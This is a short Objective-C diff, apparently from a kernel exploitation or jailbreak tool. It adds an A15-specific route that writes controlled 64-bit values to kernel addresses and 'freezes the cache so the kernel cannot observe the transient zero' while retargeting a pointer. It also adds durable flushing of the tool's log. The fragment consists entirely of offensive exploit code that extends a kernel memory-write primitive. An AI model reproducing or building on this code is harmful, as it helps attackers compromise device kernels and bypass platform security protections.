@@ -4180,6 +4180,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         @"KBULK BEGIN control=%@ data=%@ flavor=%u count=%u window=0x%lx ack=1",
         Hex64(control), Hex64(originalData), _profile->bulkReadFlavor,
         _profile->bulkReadCount, (unsigned long)windowSize]];
+    [self flushTranscriptDurably];
     [_transport beginBufferedJournal];
     _bulkReadBufferedLogging = YES;
     return YES;
@@ -4282,6 +4283,29 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         issued = [self write64MaxAtAddress:_bulkReadControl + 0x18
                                      value:value loadResult:&maxResult
                                      error:error];
+    } else if (_profile->hwxCPUSubtype == 5) {
+        // A15: freeze the cache so the kernel cannot observe the transient
+        // zero, then compose the pointer with zero+max.
+        route = @"a15-frozen-zero-max";
+        NSError *freezeError = nil;
+        BOOL frozen = [self write64MaxAtAddress:_bulkReadControl
+                                          value:UINT64_MAX
+                                          error:&freezeError] &&
+            [self write64MaxAtAddress:_bulkReadControl + 8 value:0x100
+                                error:&freezeError];
+        if (!frozen) {
+            return [self fail:[NSString stringWithFormat:
+                @"bulk pointer freeze failed: %@",
+                freezeError.localizedDescription ?: @"unknown"]
+                             code:85 error:error];
+        }
+        [self emit:@"KBULK POINTER freeze held for A15 retarget"];
+        [self flushTranscriptDurably];
+        issued = [self bootstrapWrite64AtAddress:_bulkReadControl + 0x18
+                                           value:value
+                                  zeroLoadResult:&zeroResult
+                                   maxLoadResult:&maxResult
+                                           error:error];
     } else if (UsesComposedExactWrite(_profile)) {
         route = ComposedExactWriteRoute(_profile);
         // The acknowledgement cache treats the pointer field as data, so it
